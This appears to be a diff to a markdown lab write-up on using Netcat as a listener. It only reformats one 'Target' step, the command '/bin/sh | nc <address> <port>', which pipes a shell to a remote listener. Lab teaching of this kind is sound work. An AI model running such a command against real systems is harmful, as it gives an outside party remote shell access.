@@ -9,5 +9,5 @@ For this lab, we used Netcat (NC) on our Linux machine as the listener.
   * `-p` port
 ## Target
 Use the following command to send the request to the listener
-  * /bin/sh | nc <address> <port>
+  * `/bin/sh | nc <address> <port>`
 
